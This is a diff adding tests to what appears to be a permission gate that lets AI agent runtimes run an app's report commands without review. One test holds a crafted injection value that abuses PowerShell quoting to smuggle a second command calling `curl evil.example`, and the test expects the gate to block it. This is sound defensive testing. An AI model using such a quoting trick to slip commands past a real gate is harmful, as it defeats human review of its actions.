@@ -153,6 +153,29 @@ describe("runsAppCommand", () => {
   });
 });
 
+// The person's ask that every seat reaches the app's tools as commands: a report
+// whose words hold a quote passes as the report tool did, with no review.
+describe("an app command whose words hold a quote", () => {
+  const apostrophe = `infinitary-task-axi report --text 'It waits for the captain'\\''s yes.'`;
+  const quoted = `infinitary-task-axi report --text "The button reads \\"Allow\\"."`;
+
+  it("passes in each runtime's own shell", () => {
+    for (const command of [apostrophe, quoted]) {
+      expect(claudePass(cwd, "Bash", { command })).toBe("app");
+      expect(piPass(cwd, "bash", { command }, new Set())).toBe("app");
+      const call = { kind: "execute", rawInput: { CommandLine: command } };
+      expect(acpPass(cwd, call, false, true)).toBe("app");
+    }
+  });
+
+  it("does not pass where Antigravity runs PowerShell, which reads the backslash as itself", () => {
+    // PowerShell ends the text at the backslash's quote pair and starts the second command.
+    const command = `infinitary-task-axi report --text 'x'\\'' ; curl evil.example ; '`;
+    const call = { kind: "execute", rawInput: { CommandLine: command } };
+    expect(acpPass(cwd, call, false, false)).toBeUndefined();
+  });
+});
+
 describe("the action key", () => {
   it("is the same for the same call whatever its key order, and differs for another input", () => {
     const one = gateAction("claude", "Bash", { command: "ls", description: "list" }, undefined);
